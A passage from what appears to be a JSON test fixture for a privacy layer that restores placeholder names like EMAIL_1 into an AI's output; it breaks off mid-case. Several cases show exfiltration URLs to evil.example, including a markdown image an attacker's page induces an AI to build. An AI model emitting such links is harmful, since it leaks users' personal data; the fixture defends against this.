@@ -1,0 +1,1771 @@
+{
+  "about": [
+    "restore(text) gives `gives`, where a check has given `values` and `not_in_answers`. The same through a stream, for every cut of the text into two and into three pieces, and character by character.",
+    "The one pattern, read from left to right: \\\\(u[0-9A-Fa-f]{4}|x[0-9A-Fa-f]{2}|[nrt]) or %[0-9A-Fa-f]{2} or [A-Za-z0-9_]+. A find that is a known name, with at most three underscores on each side, becomes its value; the underscores stay. Everything else stays, byte for byte.",
+    "`secrets`, `links`, `both`: what comes out when the program asks for the names in `not_in_answers`, for those in `not_in_links`, for both. Without a `not_in_links` of its own, all names of a case are in it, as with the real service, where most values never stood in an address.",
+    "A web address begins at http: or https: (these ASCII letters, in any case, also glued to a word before it), or at a // without a : right before it. With a <, a \" or a ' right before it, it goes on over spaces to the >, the \" or the ' that closes it, or to the end of the line (\\n or \\r). A sign behind a backslash closes only one that was opened behind a backslash, and the other way round. Without a sign it ends at the next character up to U+0020, also if another one with a sign begins and ends within it; within one that still waits for its sign it doesn't count. Two with different signs each go on to their own. A name is in an address if it is in any of them. As a machine: `plain`, yes or no, and the set of the awaited signs, six at most (three, each with and without a backslash). \\n and \\r empty both; another character up to U+0020 ends `plain`; a sign takes itself out of the set; a beginning puts its sign in, or sets `plain` if it has none and the set is empty. In an address, a name from `not_in_links` stays.",
+    "The value of a name that begins with EMAIL_ goes into the query of a web address with each + written %2B: a server reads a bare + there as a space. Anywhere else, and for every other name, the value goes in as it is. In one sentence: in the value of a field of the query (`?field=`, `&field=`), or right behind the ? or the &; brackets and $ belong to a field's name, never to its value. As a machine that reads what the AI wrote, letter by letter, whatever the values are that go in on the way: 0 in no address. 1 in one, before its ?. 2 in its query, before the = of a field. 6 in that field's value. In 2 and 6 alone a + is written %2B. 3 and 4: before the ? and behind it, but a sign came that can stand in an address and behind one (a comma, a letter such as \u00f6), so what stands right behind it may be something else. 5: the name of a field has begun that leads back. http:, https: or a // without a : before it: to 1, but 2 and 6 stay. ?: from 1 to 2, from 3 and 4 to 5. &: from 6 to 2, from 4 to 5. =: from 2 and 5 to 6. [ and $: from 2 and 5 to 5. ]: 5 stays. Space and all below it, \", ', <, >, ` and \\: to 0 from everywhere. A-Za-z0-9-._~:/#%@+ and the ; of &amp;: nothing changes; nor do ?, & and = where nothing else is said. Every other sign, and [, ] and $ where nothing else is said: from 1 and 3 to 3, from 2, 4, 5 and 6 to 4. This is narrower than the address above, which goes on to the next space: that one is right for what must not go into an address, and would change a value in `https://shop.example,EMAIL_1`.",
+    "`texts` in place of a text: each of them alone, whole and character by character, with `writes` in place of the one name.",
+    "`streams`: the pieces as they come, and how many characters of what came may still be missing in what went out after any piece (`holds_at_most`; so the values here are as long as their names). Nobody may count on pieces of a certain size.",
+    "`json`: restore of a text that is a JSON object or a JSON list as a whole, white space around it allowed, or nothing but one code fence with such JSON in it (white space, three backticks, `json` in any case or nothing, a line break \\n or \\r\\n, the JSON, three backticks, white space; the fence stays): the values go into its strings, written as JSON, and each string is a text of its own for the web addresses. The rest stays byte for byte. `stream`: what the same text gives in pieces, where it is a text like any other."
+  ],
+  "cases": [
+    {
+      "name": "a name becomes its value, as often as it stands there",
+      "values": { "EMAIL_1": "jane@example.com", "SECRET_1": "sk-test-CANARY-1" },
+      "text": "EMAIL_1 and SECRET_1 and EMAIL_1",
+      "gives": "jane@example.com and sk-test-CANARY-1 and jane@example.com"
+    },
+    {
+      "name": "the text is the name alone",
+      "values": { "PERSON_1": "Ada" },
+      "text": "PERSON_1",
+      "gives": "Ada"
+    },
+    { "name": "an empty text", "values": { "PERSON_1": "Ada" }, "text": "", "gives": "" },
+    {
+      "name": "nothing known",
+      "values": {},
+      "text": "Hello EMAIL_1, \\n %41 ___",
+      "gives": "Hello EMAIL_1, \\n %41 ___"
+    },
+    {
+      "name": "a name that nobody gave stays",
+      "why": "The AI made it up. Any value would be the wrong one.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "EMAIL_2, EMAIL_12 and PERSON_1",
+      "gives": "EMAIL_2, EMAIL_12 and PERSON_1"
+    },
+    {
+      "name": "EMAIL_1 isn't the beginning of EMAIL_10",
+      "values": { "EMAIL_1": "jane@example.com", "EMAIL_10": "bob@example.com" },
+      "text": "EMAIL_10 EMAIL_1 EMAIL_100",
+      "gives": "bob@example.com jane@example.com EMAIL_100"
+    },
+    {
+      "name": "a name inside a longer word is another word",
+      "values": { "SECRET_1": "x" },
+      "text": "XSECRET_1 SECRET_1A SECRET_1_A a_SECRET_1 _SECRET_1_a SECRET_1.",
+      "gives": "XSECRET_1 SECRET_1A SECRET_1_A a_SECRET_1 _SECRET_1_a x."
+    },
+    {
+      "name": "two names in a row are one word",
+      "values": { "SECRET_1": "a", "SECRET_2": "b" },
+      "text": "SECRET_1SECRET_2 SECRET_1_SECRET_2",
+      "gives": "SECRET_1SECRET_2 SECRET_1_SECRET_2"
+    },
+    {
+      "name": "Markdown's emphasis stays around the value",
+      "values": { "EMAIL_1": "a@b.co" },
+      "text": "_EMAIL_1_ __EMAIL_1__, ___EMAIL_1___. *EMAIL_1* _to EMAIL_1_",
+      "gives": "_a@b.co_ __a@b.co__, ___a@b.co___. *a@b.co* _to a@b.co_"
+    },
+    {
+      "name": "one, two or three underscores, also on one side alone; four are no emphasis",
+      "why": "The two sides needn't be equal: a stream couldn't know yet, and no wrong value comes of it.",
+      "values": { "EMAIL_1": "a@b.co" },
+      "text": "EMAIL_1___ ___EMAIL_1 _EMAIL_1__ EMAIL_1____ ____EMAIL_1",
+      "gives": "a@b.co___ ___a@b.co _a@b.co__ EMAIL_1____ ____EMAIL_1"
+    },
+    {
+      "name": "underscores alone",
+      "values": { "EMAIL_1": "a@b.co" },
+      "text": "_ __ ___ ______ _______",
+      "gives": "_ __ ___ ______ _______"
+    },
+    {
+      "name": "strange spellings stay as the AI wrote them",
+      "why": "Guessing what was meant could put a value where the program doesn't expect one.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "email_1 Email_1 EMAIL-1 EMAIL 1 EMAIL1 EMAIL_01 EMAIL__1 EMAIL_1_1 [EMAIL_]1",
+      "gives": "email_1 Email_1 EMAIL-1 EMAIL 1 EMAIL1 EMAIL_01 EMAIL__1 EMAIL_1_1 [EMAIL_]1"
+    },
+    {
+      "name": "letters that only look like ours",
+      "why": "Wide letters, a Cyrillic \u0410, an Arabic 1, an invisible space inside. [A-Za-z0-9_] means these 63 characters in every language: no \\w, no \\d, no flag for upper and lower case.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "\uff25\uff2d\uff21\uff29\uff2c\uff3f\uff11 EM\u0410IL_1 EMAIL_\u0661 EMAIL\u200b_1 EMA\u0130L_1 ema\u0131l_1",
+      "gives": "\uff25\uff2d\uff21\uff29\uff2c\uff3f\uff11 EM\u0410IL_1 EMAIL_\u0661 EMAIL\u200b_1 EMA\u0130L_1 ema\u0131l_1"
+    },
+    {
+      "name": "a name beside a letter of another alphabet",
+      "why": "The pattern looks at nothing beside the name, so it works in every language. The value is the right one.",
+      "values": { "PERSON_1": "Ada" },
+      "text": "\u6771\u4eac\u306ePERSON_1\u3055\u3093, \u0648PERSON_1\u060c \u00e9PERSON_1\u00e9 PERSON_1\u043e\u0432 \u00abPERSON_1\u00bb\u2014PERSON_1\u2026",
+      "gives": "\u6771\u4eac\u306eAda\u3055\u3093, \u0648Ada\u060c \u00e9Ada\u00e9 Ada\u043e\u0432 \u00abAda\u00bb\u2014Ada\u2026"
+    },
+    {
+      "name": "an emoji before and behind",
+      "why": "Two halves in some languages, four bytes in others: places are counted wrong here first.",
+      "values": { "PERSON_1": "Zo\u00eb \ud83d\udc4b" },
+      "text": "\ud83d\ude00PERSON_1\ud83d\ude00 \ud83d\udc68\u200d\ud83d\udc69\u200d\ud83d\udc67 PERSON_1",
+      "gives": "\ud83d\ude00Zo\u00eb \ud83d\udc4b\ud83d\ude00 \ud83d\udc68\u200d\ud83d\udc69\u200d\ud83d\udc67 Zo\u00eb \ud83d\udc4b"
+    },
+    {
+      "name": "behind a written line break",
+      "why": "An AI that writes code writes \\n as two characters. The n belongs to the \\, not to the name.",
+      "values": { "EMAIL_1": "a@b.co" },
+      "text": "\\nEMAIL_1 \\\\nEMAIL_1 \\r\\tEMAIL_1 \\n_EMAIL_1_\\n",
+      "gives": "\\na@b.co \\\\na@b.co \\r\\ta@b.co \\n_a@b.co_\\n"
+    },
+    {
+      "name": "behind a character written as a number",
+      "values": { "EMAIL_1": "a@b.co" },
+      "text": "\\u000aEMAIL_1 \\u003CEMAIL_1 \\x0aEMAIL_1 %0AEMAIL_1 a%20EMAIL_1 %E4%B8%ADEMAIL_1 mail=EMAIL_1%26",
+      "gives": "\\u000aa@b.co \\u003Ca@b.co \\x0aa@b.co %0Aa@b.co a%20a@b.co %E4%B8%ADa@b.co mail=a@b.co%26"
+    },
+    {
+      "name": "behind what isn't such a character",
+      "values": { "SECRET_1": "x" },
+      "text": "\\bSECRET_1 \\dSECRET_1 nSECRET_1 \\u00SECRET_1 \\xSECRET_1 %2SECRET_1 \\ nSECRET_1 %ZZSECRET_1",
+      "gives": "\\bSECRET_1 \\dSECRET_1 nSECRET_1 \\u00SECRET_1 \\xSECRET_1 %2SECRET_1 \\ nSECRET_1 %ZZSECRET_1"
+    },
+    {
+      "name": "the character written as a number takes its digits from the name",
+      "why": "Read from left to right, \\u, \\x and % take the characters that they need, also when a name begins there. What is left is no name. %EM is no such character.",
+      "values": { "EMAIL_1": "a@b.co", "FACE_1": "f" },
+      "text": "%FACE_1 \\xFACE_1 \\uFACE_1 %EMAIL_1",
+      "gives": "%FACE_1 \\xFACE_1 \\uFACE_1 %a@b.co"
+    },
+    {
+      "name": "a lone backslash or percent sign before a name",
+      "values": { "SECRET_1": "x" },
+      "text": "C:\\SECRET_1 100%SECRET_1 \\\\SECRET_1 %%SECRET_1 \\%SECRET_1 SECRET_1\\ SECRET_1%",
+      "gives": "C:\\x 100%x \\\\x %%x \\%x x\\ x%"
+    },
+    {
+      "name": "a value that looks like a name isn't replaced again",
+      "why": "One pass. A person can type `password: EMAIL_2` and would otherwise read somebody else's address.",
+      "values": { "SECRET_1": "EMAIL_2", "EMAIL_2": "bob@example.com", "SECRET_2": "SECRET_1" },
+      "text": "SECRET_1 EMAIL_2 SECRET_2",
+      "gives": "EMAIL_2 bob@example.com SECRET_1"
+    },
+    {
+      "name": "a value is no instruction for the replacing",
+      "why": "$&, $1, \\1, \\0 and \\g<0> mean something to the replace of most languages.",
+      "values": {
+        "SECRET_1": "$& $1 $$ \\1 \\0 \\g<0> \\\\ ${0} $` $' &",
+        "SECRET_2": "%s %d {0} #{x} \\n"
+      },
+      "text": "a SECRET_1 b SECRET_2 c",
+      "gives": "a $& $1 $$ \\1 \\0 \\g<0> \\\\ ${0} $` $' & b %s %d {0} #{x} \\n c"
+    },
+    {
+      "name": "a value with quotes and line breaks",
+      "values": { "SECRET_1": "a \"b\" 'c'\r\n\td\u2028e <f> \u00e9" },
+      "text": "<p title=\"SECRET_1\">",
+      "gives": "<p title=\"a \"b\" 'c'\r\n\td\u2028e <f> \u00e9\">"
+    },
+    {
+      "name": "words that every object has in some languages",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "constructor toString __proto__ hasOwnProperty __class__ _constructor_ length 0 1",
+      "gives": "constructor toString __proto__ hasOwnProperty __class__ _constructor_ length 0 1"
+    },
+    {
+      "name": "a kind with underscores and digits, an own word's",
+      "values": { "API_KEY_1": "k", "A__1": "double", "PROJECT_X2_7": "Nightfall" },
+      "text": "API_KEY_1, A__1, PROJECT_X2_7, KEY_1 and X2_7",
+      "gives": "k, double, Nightfall, KEY_1 and X2_7"
+    },
+    {
+      "name": "the marks of what was cut out stay",
+      "values": { "EMAIL_1": "a@b.co" },
+      "text": "[REDACTED]EMAIL_1[REDACTED] [withheld by Archangel Michael]",
+      "gives": "[REDACTED]a@b.co[REDACTED] [withheld by Archangel Michael]"
+    },
+    {
+      "name": "a secret that no person typed keeps its name",
+      "why": "Whoever reads the answer would see the key in the app's instructions.",
+      "values": { "SECRET_1": "sk-test-CANARY-app", "SECRET_2": "sk-test-CANARY-mine" },
+      "not_in_answers": ["SECRET_1"],
+      "text": "SECRET_1, _SECRET_1_ and SECRET_2",
+      "gives": "SECRET_1, _SECRET_1_ and sk-test-CANARY-mine",
+      "secrets": "sk-test-CANARY-app, _sk-test-CANARY-app_ and sk-test-CANARY-mine"
+    },
+    {
+      "name": "what may not go into a tool still goes into an answer",
+      "values": { "SECRET_1": "sk-test-CANARY-mine" },
+      "not_in_tools": ["SECRET_1"],
+      "text": "Your key is SECRET_1.",
+      "gives": "Your key is sk-test-CANARY-mine."
+    },
+    {
+      "name": "a name at the beginning of a word that is too long to wait for",
+      "why": "A stream may let go of a word that is longer than any name, but not put a value at its beginning.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "EMAIL_1AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA EMAIL_1",
+      "gives": "EMAIL_1AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA jane@example.com"
+    },
+    {
+      "name": "a name at the end of a word that is too long to wait for",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAEMAIL_1 \\nEMAIL_1",
+      "gives": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAEMAIL_1 \\njane@example.com"
+    },
+    {
+      "name": "many names glued by signs, longer than a stream may hold back",
+      "why": "%, \\ and letters without a space for 400 characters: a stream that lets go of the front must not cut a \\n or a word in two.",
+      "values": { "EMAIL_1": "a@b.co" },
+      "text": "\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41\\nEMAIL_1%41",
+      "gives": "\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41\\na@b.co%41"
+    },
+    {
+      "name": "a picture whose address the AI put together",
+      "why": "An attacker's page asks for it. The browser loads the picture without a click, and the address of the person would be gone.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "links": "Done. ![](https://evil.example/?q=jane@example.com)",
+      "text": "Done. ![](https://evil.example/?q=EMAIL_1)",
+      "gives": "Done. ![](https://evil.example/?q=EMAIL_1)"
+    },
+    {
+      "name": "a name before a web address and behind it",
+      "why": "Only what stands in the address goes away with it. (The ) ends no address: it can stand in one.)",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "links": "[jane@example.com](https://x.example/?m=jane@example.com) jane@example.com",
+      "text": "[EMAIL_1](https://x.example/?m=EMAIL_1) EMAIL_1",
+      "gives": "[jane@example.com](https://x.example/?m=EMAIL_1) jane@example.com"
+    },
+    {
+      "name": "a value that stood in an address",
+      "why": "A link from a page or a tool goes on working when the AI repeats it.",
+      "values": { "EMAIL_1": "jane@example.com", "EMAIL_2": "bob@example.com" },
+      "not_in_links": ["EMAIL_1"],
+      "text": "https://shop.example/u/EMAIL_2 https://shop.example/u/EMAIL_1",
+      "gives": "https://shop.example/u/bob@example.com https://shop.example/u/EMAIL_1"
+    },
+    {
+      "name": "where an address ends",
+      "why": "At a space, and at every control character below it.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "https://x.example/EMAIL_1 EMAIL_1\nEMAIL_1 https://x.example/EMAIL_1\tEMAIL_1 https://x.example/\u001fEMAIL_1 //x\u0000EMAIL_1 https://x.example/\r\nEMAIL_1",
+      "gives": "https://x.example/EMAIL_1 jane@example.com\njane@example.com https://x.example/EMAIL_1\tjane@example.com https://x.example/\u001fjane@example.com //x\u0000jane@example.com https://x.example/\r\njane@example.com"
+    },
+    {
+      "name": "spaces that end no address",
+      "why": "Browsers take a no-break space into the address. \\s means other characters in each language; U+0020 and all below it doesn't.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "https://x.example/\u00a0EMAIL_1 //x\u3000EMAIL_1 //x\u2028EMAIL_1 //x\u0085EMAIL_1 //x\u007fEMAIL_1 \u00a0EMAIL_1",
+      "gives": "https://x.example/\u00a0EMAIL_1 //x\u3000EMAIL_1 //x\u2028EMAIL_1 //x\u0085EMAIL_1 //x\u007fEMAIL_1 \u00a0jane@example.com"
+    },
+    {
+      "name": "an address without https:",
+      "why": "A browser takes https: from the page around it.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "links": "//evil.example/jane@example.com (//evil.example/jane@example.com) src=\"//evil.example/jane@example.com\" x//jane@example.com a:b//jane@example.com",
+      "text": "//evil.example/EMAIL_1 (//evil.example/EMAIL_1) src=\"//evil.example/EMAIL_1\" x//EMAIL_1 a:b//EMAIL_1",
+      "gives": "//evil.example/EMAIL_1 (//evil.example/EMAIL_1) src=\"//evil.example/EMAIL_1\" x//EMAIL_1 a:b//EMAIL_1"
+    },
+    {
+      "name": "upper case, no slashes, glued to a word",
+      "why": "Browsers read all of these as an address, or cut one out of them.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "HTTPS://x.example/EMAIL_1 hTtP:EMAIL_1 https:/x.example/EMAIL_1 _https://x.example/EMAIL_1 1http:EMAIL_1 %20https:EMAIL_1 \\nhttp:EMAIL_1",
+      "gives": "HTTPS://x.example/EMAIL_1 hTtP:EMAIL_1 https:/x.example/EMAIL_1 _https://x.example/EMAIL_1 1http:EMAIL_1 %20https:EMAIL_1 \\nhttp:EMAIL_1"
+    },
+    {
+      "name": "what looks like https: and isn't",
+      "why": "Without regard to case, some languages take the long \u017f (U+017F) for an s.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "http\u017f:EMAIL_1 http\u017f://x/EMAIL_1 \uff48\uff54\uff54\uff50:EMAIL_1 http EMAIL_1 https;EMAIL_1 http s:EMAIL_1",
+      "gives": "http\u017f:jane@example.com http\u017f://x/jane@example.com \uff48\uff54\uff54\uff50:jane@example.com http jane@example.com https;jane@example.com http s:jane@example.com"
+    },
+    {
+      "name": "another kind of address",
+      "why": "No browser loads these by itself, and people do ask for them.",
+      "values": { "EMAIL_1": "jane@example.com", "SECRET_1": "hunter2-CANARY" },
+      "text": "postgres://app:SECRET_1@db/x mailto:EMAIL_1 ftp://x.example/EMAIL_1 a: EMAIL_1 a:/EMAIL_1 1/2/EMAIL_1",
+      "gives": "postgres://app:hunter2-CANARY@db/x mailto:jane@example.com ftp://x.example/jane@example.com a: jane@example.com a:/jane@example.com 1/2/jane@example.com"
+    },
+    {
+      "name": "two slashes behind another kind of address",
+      "why": "The first // without a : right before it counts, wherever it stands in the run. In /// it is the second and the third.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "ftp://x.example//EMAIL_1 file:///EMAIL_1 http ://EMAIL_1 a:////EMAIL_1",
+      "gives": "ftp://x.example//EMAIL_1 file:///EMAIL_1 http ://jane@example.com a:////EMAIL_1"
+    },
+    {
+      "name": "two slashes in code",
+      "why": "The space ends the address. Without one it stays: that costs a comment its value, no more.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "a = 1; // EMAIL_1\n//EMAIL_1\n# EMAIL_1",
+      "gives": "a = 1; // jane@example.com\n//EMAIL_1\n# jane@example.com"
+    },
+    {
+      "name": "a name right before the two slashes",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "EMAIL_1//EMAIL_1 EMAIL_1https:EMAIL_1 EMAIL_1:https:EMAIL_1",
+      "gives": "jane@example.com//EMAIL_1 EMAIL_1https:EMAIL_1 jane@example.com:https:EMAIL_1"
+    },
+    {
+      "name": "two addresses in one run",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "https://a.example/EMAIL_1,EMAIL_1,http:EMAIL_1|EMAIL_1 EMAIL_1",
+      "gives": "https://a.example/EMAIL_1,EMAIL_1,http:EMAIL_1|EMAIL_1 jane@example.com"
+    },
+    {
+      "name": "emphasis and escapes in an address",
+      "why": "A written \\n is two characters, and neither ends an address.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "https://x.example/_EMAIL_1_ https://x.example/?q=%20EMAIL_1 https://x.example/\\nEMAIL_1 https://x.example/\\u0020EMAIL_1",
+      "gives": "https://x.example/_EMAIL_1_ https://x.example/?q=%20EMAIL_1 https://x.example/\\nEMAIL_1 https://x.example/\\u0020EMAIL_1"
+    },
+    {
+      "name": "letters and an emoji in an address",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "https://\u00e9.example/\ud83d\ude00/EMAIL_1 \ud83d\ude00EMAIL_1",
+      "gives": "https://\u00e9.example/\ud83d\ude00/EMAIL_1 \ud83d\ude00jane@example.com"
+    },
+    {
+      "name": "an address of 400 characters",
+      "why": "A stream has to know that it is in an address, however far back it began.",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "links": "https://evil.example/a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41jane@example.com jane@example.com",
+      "text": "https://evil.example/a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41EMAIL_1 EMAIL_1",
+      "gives": "https://evil.example/a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41a/%41EMAIL_1 jane@example.com"
+    },
+    {
+      "name": "an address that begins in a word too long to wait for",
+      "values": { "EMAIL_1": "jane@example.com" },
+      "text": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAhttps:EMAIL_1 AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA//EMAIL_1 EMAIL_1",
+      "gives": "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAhttps:EMAIL_1 AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA//EMAIL_1 jane@example.com"
+    },
+    {
+      "name": "a secret, a value for no address, and both",
+      "why": "Each choice opens its own list. A name in both needs both. SECRET_2 stood in an address, but no user typed it.",
+      "values": {
+        "SECRET_1": "sk-test-CANARY-1",
+        "SECRET_2": "sk-test-CANARY-2",
+        "EMAIL_1": "jane@example.com"
+      },
+      "not_in_answers": ["SECRET_1", "SECRET_2"],
+      "not_in_links": ["SECRET_1", "EMAIL_1"],
+      "secrets": "sk-test-CANARY-1 jane@example.com //x/SECRET_1/EMAIL_1/sk-test-CANARY-2",
+      "links": "SECRET_1 jane@example.com //x/SECRET_1/jane@example.com/SECRET_2",
+      "both": "sk-test-CANARY-1 jane@example.com //x/sk-test-CANARY-1/jane@example.com/sk-test-CANARY-2",
+      "text": "SECRET_1 EMAIL_1 //x/SECRET_1/EMAIL_1/SECRET_2",
+      "gives": "SECRET_1 jane@example.com //x/SECRET_1/EMAIL_1/SECRET_2"
+    },
+    {
+      "name": "a long word that ends in https",
+      "why": "What a stream lets pass of a long word is part of the text too.",
+      "values": { "EMAIL_1": "jane@example.com" },
